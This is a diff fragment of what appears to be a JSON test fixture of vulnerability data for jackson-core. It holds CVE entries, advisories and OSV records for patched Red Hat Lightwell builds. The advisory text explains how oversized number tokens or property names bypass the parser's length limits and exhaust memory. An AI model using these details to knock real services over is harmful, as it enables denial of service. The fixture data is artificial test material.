+       "published": "2026-02-28T02:01:05Z",
+       "purls": {},
+       "sboms": [
+        {
+         "authors": [],
+         "data_licenses": [],
+         "document_id": "urn:uuid:2_17_3_rhlw_00006-cdx/1",
+         "id": "urn:uuid:01a2835d-791d-745f-a0be-847e1c9e03f2",
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "cyclonedx"
+         },
+         "name": "jackson-core-2.17.3-rhlw-00006",
+         "number_of_packages": 2,
+         "published": null,
+         "purl_statuses": {
+          "fixed": [
+           {
+            "base": {
+             "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core",
+             "uuid": "3d52e8ff-d4e2-5fff-b783-b9b09962cbcb"
+            },
+            "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00006",
+            "qualifiers": {},
+            "uuid": "fa90fd88-d2f0-59af-a2e2-695e4f99a782",
+            "version": {
+             "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00006",
+             "uuid": "fa90fd88-d2f0-59af-a2e2-695e4f99a782",
+             "version": "2.17.3.rhlw-00006"
+            }
+           }
+          ]
+         },
+         "suppliers": [],
+         "version": "1"
+        },
+        {
+         "authors": [],
+         "data_licenses": [],
+         "document_id": "urn:uuid:2_17_3_rhlw_00005-cdx/1",
+         "id": "urn:uuid:01a2835d-790f-745d-bafe-fc6edebaf985",
+         "labels": {
+          "source": "TrustifyContext",
+          "type": "cyclonedx"
+         },
+         "name": "jackson-core-2.17.3-rhlw-00005",
+         "number_of_packages": 2,
+         "published": null,
+         "purl_statuses": {
+          "fixed": [
+           {
+            "base": {
+             "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core",
+             "uuid": "3d52e8ff-d4e2-5fff-b783-b9b09962cbcb"
+            },
+            "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00005",
+            "qualifiers": {},
+            "uuid": "d4a90ac4-f26f-5304-be02-491f043e1073",
+            "version": {
+             "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core@2.17.3.rhlw-00005",
+             "uuid": "d4a90ac4-f26f-5304-be02-491f043e1073",
+             "version": "2.17.3.rhlw-00005"
+            }
+           }
+          ]
+         },
+         "suppliers": [],
+         "version": "1"
+        }
+       ],
+       "scores": [
+        {
+         "severity": "medium",
+         "type": "4.0",
+         "value": 6.9,
+         "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:L/SC:N/SI:N/SA:N"
+        }
+       ],
+       "title": "jackson-core: Number Length Constraint Bypass in Async Parser Leads to Potential DoS Condition",
+       "uuid": "urn:uuid:90aa8858-082e-4779-825b-c9d2b5ab54da",
+       "withdrawn": null
+      },
+      {
+       "document_id": "RHLW-2026-7dcb1a44e2edeb0e",
+       "identifier": "RHLW-2026-7dcb1a44e2edeb0e",
+       "issuer": null,
+       "labels": {
+        "source": "TrustifyContext",
+        "type": "osv"
+       },
+       "modified": "2026-11-12T11:03:26Z",
+       "number_of_vulnerabilities": 4,
+       "published": "2026-11-12T11:03:26Z",
+       "purls": {},
+       "sboms": [],
+       "scores": [],
+       "title": "Lightwell Security Advisory: jackson-core 2.17.3.rhlw-00005",
+       "uuid": "urn:uuid:b5570b10-22aa-4ebe-9cd3-1bda639e3ebb",
+       "withdrawn": null
+      }
+     ],
+     "base_score": {
+      "score": 6.9,
+      "severity": "medium",
+      "type": "4.0"
+     },
+     "cwes": [
+      "CWE-770"
+     ],
+     "description": "The non-blocking (asynchronous) JSON parser in jackson-core does not enforce the maxNumberLength constraint defined in StreamReadConstraints (default: 1000 characters). An attacker able to submit JSON to an application that uses the async parser API can supply a number token of arbitrary length, leading to excessive memory allocation and potential CPU exhaustion, resulting in a denial of service.\n\n\n\nThe synchronous parser enforces this limit correctly, so the constraint is applied inconsistently depending on which parsing API the application uses.\n\n\n\nRoot cause: the async parsing path in NonBlockingUtf8JsonParserBase and related classes never invokes the number length validation methods. Number parsing methods such as _finishNumberIntegralPart() accumulate digits into the TextBuffer without any length check, then call _valueComplete() to finalize the token. _valueComplete() does not call resetInt() or resetFloat(), which are the methods in ParserBase where validateIntegerLength() and validateFPLength() are performed. Because that validation step is skipped, maxNumberLength is never enforced on the async code path.\n\n\n\nImpact: an attacker sending a JSON document containing an arbitrarily long number to an application using the async parser (for example a Spring WebFlux or other reactive application) can cause unbounded allocation in the TextBuffer and an OutOfMemoryError. If the application subsequently calls getBigIntegerValue() or getDecimalValue(), the JVM may additionally be tied up in O(n^2) BigInteger parsing, causing CPU-based denial of service.\n\n\n\nNo privileges or user interaction beyond the ability to submit data for parsing are required.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from version 2.15.0 through 2.18.5 and from 2.19.0 through 2.21.0, and tools.jackson.core:jackson-core from 3.0.0 through 3.0.x.\n\n\n\nVersions prior to 2.15.0 are not affected, because StreamReadConstraints -- which defines the maxNumberLength setting -- was first introduced in jackson-core 2.15.0, so no such constraint exists to be bypassed in earlier releases. Note that GHSA-72hv-8253-57qq records the lower bound of the affected 2.x range as 2.0.0.",
+     "discovered": null,
+     "exploits": [],
+     "identifier": "CVE-2026-18401",
+     "modified": "2026-08-04T17:59:07.408Z",
+     "normative": true,
+     "published": "2026-08-04T14:23:27.174Z",
+     "released": null,
+     "reserved": "2026-07-30T15:20:53.701Z",
+     "title": "jackson-core: Number length constraint bypass in non-blocking (async) JSON parser leads to potential denial of service",
+     "withdrawn": null
+    },
+    "status": 200
+   },
+   "CVE-2026-68498": {
+    "body": {
+     "advisories": [
+      {
+       "document_id": "CVE-2026-68498",
+       "identifier": "CVE-2026-68498",
+       "issuer": {
+        "cpe_key": null,
+        "id": "dbc27adc-6c4d-4e75-b54a-c662d4eac8af",
+        "name": "HeroDevs",
+        "website": null
+       },
+       "labels": {
+        "source": "TrustifyContext",
+        "type": "cve"
+       },
+       "modified": "2026-10-20T18:08:01.96Z",
+       "number_of_vulnerabilities": 1,
+       "published": "2026-10-16T21:11:03.551Z",
+       "purls": {},
+       "sboms": [],
+       "scores": [
+        {
+         "severity": "high",
+         "type": "3.1",
+         "value": 7.5,
+         "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+        }
+       ],
+       "title": "jackson-core: Delayed maxNameLength enforcement for char-backed input (ReaderBasedJsonParser) allows memory-exhaustion denial of service",
+       "uuid": "urn:uuid:6be8ffae-1682-4273-8d0c-ce50faaae78a",
+       "withdrawn": null
+      },
+      {
+       "document_id": "RHLW-2026-18cc190ee66fb1ed",
+       "identifier": "RHLW-2026-18cc190ee66fb1ed",
+       "issuer": null,
+       "labels": {
+        "source": "TrustifyContext",
+        "type": "osv"
+       },
+       "modified": "2026-11-15T16:28:54Z",
+       "number_of_vulnerabilities": 1,
+       "published": "2026-11-15T16:28:54Z",
+       "purls": {},
+       "sboms": [],
+       "scores": [],
+       "title": "Lightwell Security Advisory: jackson-core 2.17.3.rhlw-00006",
+       "uuid": "urn:uuid:74d40262-e683-48e1-aa0b-4f7a14258781",
+       "withdrawn": null
+      }
+     ],
+     "base_score": {
+      "score": 7.5,
+      "severity": "high",
+      "type": "3.1"
+     },
+     "cwes": [
+      "CWE-400"
+     ],
+     "description": "StreamReadConstraints.maxNameLength (default 50,000 characters) is intended to bound how much memory a single JSON Object property name can consume while being parsed, independently of the much larger maxStringLength (default 100,000,000 characters) that bounds ordinary string values. For parsers built over character input \u2014 Reader, String or char[] sources, all served by ReaderBasedJsonParser \u2014 that bound is not applied while the name is being accumulated. The code path instead re-uses the string-value length check, which is roughly 2000x larger by default.\n\n\n\nIn the character-input slow path, ReaderBasedJsonParser._parseName2() accumulates the name into the TextBuffer and, when a segment fills, calls TextBuffer.finishCurrentSegment(), which validates only maxStringLength. The correct check, StreamReadConstraints.validateNameLength(int), is reached afterwards in CharsToNameCanonicalizer.findSymbol(), once the entire name has been scanned to its closing quote. By that point the full name \u2014 up to maxStringLength characters \u2014 has already been buffered in memory.\n\n\n\nA remote attacker who can have a single sufficiently long JSON Object property name parsed through this path can force allocation on the order of 100,000,000 characters (approximately 200 MB, with segment bookkeeping pushing real peak usage higher) before any StreamConstraintsException is thrown, instead of the approximately 50,000-character (about 100 KB) bound the API promises. Repeating this across concurrent requests can exhaust the heap and crash the process. No authentication or user interaction is required. Because StreamReadConstraints.maxDocumentLength is disabled by default (-1), nothing else bounds the token first, so the issue is exploitable under default configuration.\n\n\n\nByte-input parsers are not affected: UTF8StreamJsonParser, UTF8DataInputJsonParser and the non-blocking (async) parsers re-validate maxNameLength on every growth of the name-decode buffer via ParserBase._growNameDecodeBuffer(), rejecting an oversized name after allocating only tens of kilobytes. Applications are exposed when untrusted JSON is parsed from a String, Reader or char[] \u2014 for example an HTTP request body already read into a String \u2014 rather than from raw UTF-8 bytes.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from 2.16.0 and tools.jackson.core:jackson-core from 3.0.0. Releases before 2.16.0 are not affected, because StreamReadConstraints.maxNameLength was first introduced in jackson-core 2.16.0.",
+     "discovered": null,
+     "exploits": [],
+     "identifier": "CVE-2026-68498",
+     "modified": "2026-10-20T18:08:01.96Z",
+     "normative": true,
+     "published": "2026-10-16T21:11:03.551Z",
+     "released": null,
+     "reserved": "2026-07-30T15:20:37.473Z",
+     "title": "jackson-core: Delayed maxNameLength enforcement for char-backed input (ReaderBasedJsonParser) allows memory-exhaustion denial of service",
+     "withdrawn": null
+    },
+    "status": 200
+   }
+  },
+  "vulnerability_list": {
+   "items": [
+    {
+     "base_score": {
+      "score": 7.5,
+      "severity": "high",
+      "type": "3.1"
+     },
+     "cwes": [
+      "CWE-400"
+     ],
+     "description": "StreamReadConstraints.maxNameLength (default 50,000 characters) is intended to bound how much memory a single JSON Object property name can consume while being parsed, independently of the much larger maxStringLength (default 100,000,000 characters) that bounds ordinary string values. For parsers built over character input \u2014 Reader, String or char[] sources, all served by ReaderBasedJsonParser \u2014 that bound is not applied while the name is being accumulated. The code path instead re-uses the string-value length check, which is roughly 2000x larger by default.\n\n\n\nIn the character-input slow path, ReaderBasedJsonParser._parseName2() accumulates the name into the TextBuffer and, when a segment fills, calls TextBuffer.finishCurrentSegment(), which validates only maxStringLength. The correct check, StreamReadConstraints.validateNameLength(int), is reached afterwards in CharsToNameCanonicalizer.findSymbol(), once the entire name has been scanned to its closing quote. By that point the full name \u2014 up to maxStringLength characters \u2014 has already been buffered in memory.\n\n\n\nA remote attacker who can have a single sufficiently long JSON Object property name parsed through this path can force allocation on the order of 100,000,000 characters (approximately 200 MB, with segment bookkeeping pushing real peak usage higher) before any StreamConstraintsException is thrown, instead of the approximately 50,000-character (about 100 KB) bound the API promises. Repeating this across concurrent requests can exhaust the heap and crash the process. No authentication or user interaction is required. Because StreamReadConstraints.maxDocumentLength is disabled by default (-1), nothing else bounds the token first, so the issue is exploitable under default configuration.\n\n\n\nByte-input parsers are not affected: UTF8StreamJsonParser, UTF8DataInputJsonParser and the non-blocking (async) parsers re-validate maxNameLength on every growth of the name-decode buffer via ParserBase._growNameDecodeBuffer(), rejecting an oversized name after allocating only tens of kilobytes. Applications are exposed when untrusted JSON is parsed from a String, Reader or char[] \u2014 for example an HTTP request body already read into a String \u2014 rather than from raw UTF-8 bytes.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from 2.16.0 and tools.jackson.core:jackson-core from 3.0.0. Releases before 2.16.0 are not affected, because StreamReadConstraints.maxNameLength was first introduced in jackson-core 2.16.0.",
+     "discovered": null,
+     "identifier": "CVE-2026-68498",
+     "modified": "2026-10-20T18:08:01.96Z",
+     "normative": true,
+     "published": "2026-10-16T21:11:03.551Z",
+     "released": null,
+     "reserved": "2026-07-30T15:20:37.473Z",
+     "title": "jackson-core: Delayed maxNameLength enforcement for char-backed input (ReaderBasedJsonParser) allows memory-exhaustion denial of service",
+     "withdrawn": null
+    },
+    {
+     "base_score": {
+      "score": 6.9,
+      "severity": "medium",
+      "type": "4.0"
+     },
+     "cwes": [
+      "CWE-770"
+     ],
+     "description": "The non-blocking (asynchronous) JSON parser in jackson-core does not enforce the maxNumberLength constraint defined in StreamReadConstraints (default: 1000 characters). An attacker able to submit JSON to an application that uses the async parser API can supply a number token of arbitrary length, leading to excessive memory allocation and potential CPU exhaustion, resulting in a denial of service.\n\n\n\nThe synchronous parser enforces this limit correctly, so the constraint is applied inconsistently depending on which parsing API the application uses.\n\n\n\nRoot cause: the async parsing path in NonBlockingUtf8JsonParserBase and related classes never invokes the number length validation methods. Number parsing methods such as _finishNumberIntegralPart() accumulate digits into the TextBuffer without any length check, then call _valueComplete() to finalize the token. _valueComplete() does not call resetInt() or resetFloat(), which are the methods in ParserBase where validateIntegerLength() and validateFPLength() are performed. Because that validation step is skipped, maxNumberLength is never enforced on the async code path.\n\n\n\nImpact: an attacker sending a JSON document containing an arbitrarily long number to an application using the async parser (for example a Spring WebFlux or other reactive application) can cause unbounded allocation in the TextBuffer and an OutOfMemoryError. If the application subsequently calls getBigIntegerValue() or getDecimalValue(), the JVM may additionally be tied up in O(n^2) BigInteger parsing, causing CPU-based denial of service.\n\n\n\nNo privileges or user interaction beyond the ability to submit data for parsing are required.\n\n\n\nThis issue affects com.fasterxml.jackson.core:jackson-core from version 2.15.0 through 2.18.5 and from 2.19.0 through 2.21.0, and tools.jackson.core:jackson-core from 3.0.0 through 3.0.x.\n\n\n\nVersions prior to 2.15.0 are not affected, because StreamReadConstraints -- which defines the maxNumberLength setting -- was first introduced in jackson-core 2.15.0, so no such constraint exists to be bypassed in earlier releases. Note that GHSA-72hv-8253-57qq records the lower bound of the affected 2.x range as 2.0.0.",
+     "discovered": null,
+     "identifier": "CVE-2026-18401",
+     "modified": "2026-08-04T17:59:07.408Z",
+     "normative": true,
+     "published": "2026-08-04T14:23:27.174Z",
+     "released": null,
+     "reserved": "2026-07-30T15:20:53.701Z",
+     "title": "jackson-core: Number length constraint bypass in non-blocking (async) JSON parser leads to potential denial of service",
+     "withdrawn": null
+    }
+   ]
+  }
+ },
+ "records": [
+  {
+   "affected": [
+    {
+     "database_specific": {
+      "lightwell": {
+       "backport_base_version": "2.17.3",
+       "remediated_version": "2.17.3.rhlw-00006",
+       "repository_url": "https://packages.redhat.com/lightwell/java/remediated/"
+      }
+     },
+     "package": {
+      "ecosystem": "Red Hat Lightwell:Maven",
+      "name": "com.fasterxml.jackson.core:jackson-core",
+      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core"
+     },
+     "ranges": [
+      {
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "2.17.3.rhlw-00006"
+        }
+       ],
+       "type": "ECOSYSTEM"
+      }
+     ],
+     "versions": [
+      "2.17.3"
+     ]
+    }
+   ],
+   "credits": [
+    {
+     "name": "Red Hat Lightwell",
+     "type": "REMEDIATION_DEVELOPER"
+    }
+   ],
+   "details": "Red Hat Lightwell has released com.fasterxml.jackson.core:jackson-core 2.17.3.rhlw-00006 with a backported security fix.\n\nCVE-2026-68498: jackson-core: Delayed maxNameLength enforcement for char-backed input (ReaderBasedJsonParser) allows memory-exhaustion denial of service\n\nThis patched artifact is a drop-in replacement for com.fasterxml.jackson.core:jackson-core 2.17.3 from Maven Central.",
+   "id": "RHLW-2026-18cc190ee66fb1ed",
+   "modified": "2026-11-15T16:28:54Z",
+   "published": "2026-11-15T16:28:54Z",
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://repo.maven.apache.org/maven2"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/CVEProject/cvelistV5/tree/main/cves/2026/68xxx/CVE-2026-68498.json"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/blob/2.x/release-notes/VERSION-2.x"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/blob/3.x/release-notes/VERSION"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/security/advisories/GHSA-649p-m576-vr99"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-68498"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/commit/2cd206de1163e3fcff7bdaca425274f00668b075"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1643"
+    },
+    {
+     "type": "PACKAGE",
+     "url": "https://github.com/FasterXML/jackson-core"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/advisories/GHSA-649p-m576-vr99"
+    }
+   ],
+   "schema_version": "1.9.2",
+   "severity": [
+    {
+     "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+     "type": "CVSS_V3"
+    }
+   ],
+   "summary": "Lightwell Security Advisory: jackson-core 2.17.3.rhlw-00006",
+   "upstream": [
+    "CVE-2026-68498",
+    "GHSA-649p-m576-vr99"
+   ]
+  },
+  {
+   "affected": [
+    {
+     "database_specific": {
+      "lightwell": {
+       "backport_base_version": "2.17.3",
+       "remediated_version": "2.17.3.rhlw-00005",
+       "repository_url": "https://packages.redhat.com/lightwell/java/remediated/"
+      }
+     },
+     "package": {
+      "ecosystem": "Red Hat Lightwell:Maven",
+      "name": "com.fasterxml.jackson.core:jackson-core",
+      "purl": "pkg:maven/com.fasterxml.jackson.core/jackson-core"
+     },
+     "ranges": [
+      {
+       "events": [
+        {
+         "introduced": "0"
+        },
+        {
+         "fixed": "2.17.3.rhlw-00005"
+        }
+       ],
+       "type": "ECOSYSTEM"
+      }
+     ],
+     "versions": [
+      "2.17.3"
+     ]
+    }
+   ],
+   "credits": [
+    {
+     "name": "Red Hat Lightwell",
+     "type": "REMEDIATION_DEVELOPER"
+    }
+   ],
+   "details": "Red Hat Lightwell has released com.fasterxml.jackson.core:jackson-core 2.17.3.rhlw-00005 with backported fixes for CVE-2026-18401, CVE-2026-68494, CVE-2026-89407, and CVE-2026-89425.\n\nCVE-2026-18401: jackson-core: Number length constraint bypass in non-blocking (async) JSON parser leads to potential denial of service\n\nCVE-2026-68494: jackson-core: Async parser maxNumberLength bypass via chunked digit accumulation (incomplete fix for CVE-2026-18401 / GHSA-72hv-8253-57qq)\n\nCVE-2026-89407: jackson-core: quadratic backtracking in NumberInput.PATTERN_FLOAT via looksLikeValidNumber() enables ReDoS\n\nCVE-2026-89425: jackson-core: UTF8DataInputJsonParser._reportInvalidToken() does not honor maxErrorTokenLength, allowing unbounded StringBuilder growth\n\nThis patched artifact is a drop-in replacement for com.fasterxml.jackson.core:jackson-core 2.17.3 from Maven Central.",
+   "id": "RHLW-2026-7dcb1a44e2edeb0e",
+   "modified": "2026-11-12T11:03:26Z",
+   "published": "2026-11-12T11:03:26Z",
+   "references": [
+    {
+     "type": "WEB",
+     "url": "https://repo.maven.apache.org/maven2"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/CVEProject/cvelistV5/tree/main/cves/2026/18xxx/CVE-2026-18401.json"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/security/advisories/GHSA-72hv-8253-57qq"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-18401"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/commit/b0c428e6f993e1b5ece5c1c3cb2523e887cd52cf"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1555"
+    },
+    {
+     "type": "PACKAGE",
+     "url": "https://github.com/FasterXML/jackson-core"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/advisories/GHSA-72hv-8253-57qq"
+    },
+    {
+     "type": "WEB",
+     "url": "https://www.cve.org/CVERecord?id=CVE-2026-18401"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/CVEProject/cvelistV5/tree/main/cves/2026/68xxx/CVE-2026-68494.json"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/security/advisories/GHSA-r7wm-3cxj-wff9"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-68494"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/commit/050b429804dce2a7e08f0be1b0b4c3d040fdb9cd"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/commit/4cdd529749da396cc7edf6d4a2aad41d47902641"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/commit/c5941e5aae7fd5aeac55d66933cfb82b9aabeef8"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1611"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/advisories/GHSA-r7wm-3cxj-wff9"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/CVEProject/cvelistV5/tree/main/cves/2026/89xxx/CVE-2026-89407.json"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/security/advisories/GHSA-p6pp-m3f8-5c89"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-89407"
+    },
+    {
+     "type": "REPORT",
+     "url": "https://github.com/FasterXML/jackson-core/issues/1649"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1650"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1701"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/advisories/GHSA-p6pp-m3f8-5c89"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/CVEProject/cvelistV5/tree/main/cves/2026/89xxx/CVE-2026-89425.json"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/FasterXML/jackson-core/security/advisories/GHSA-7hhh-6rmp-j9qf"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-89425"
+    },
+    {
+     "type": "FIX",
+     "url": "https://github.com/FasterXML/jackson-core/pull/1698"
+    },
+    {
+     "type": "ADVISORY",
+     "url": "https://github.com/advisories/GHSA-7hhh-6rmp-j9qf"
+    }
+   ],
+   "schema_version": "1.9.2",
+   "severity": [
+    {
+     "score": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H",
+     "type": "CVSS_V3"
+    }
+   ],
+   "summary": "Lightwell Security Advisory: jackson-core 2.17.3.rhlw-00005",
+   "upstream": [
+    "CVE-2026-18401",
+    "CVE-2026-68494",
+    "CVE-2026-89407",
+    "CVE-2026-89425",
+    "GHSA-72hv-8253-57qq",
+    "GHSA-r7wm-3cxj-wff9",
+    "GHSA-p6pp-m3f8-5c89",
+    "GHSA-7hhh-6rmp-j9qf"
+   ]
+  }
+ ],
+ "scenario": "lightwell_build_collision_jackson_core",
+ "source_revision": "309147da49f1a0be83dc39bd57170d0945d92ed5"
+}
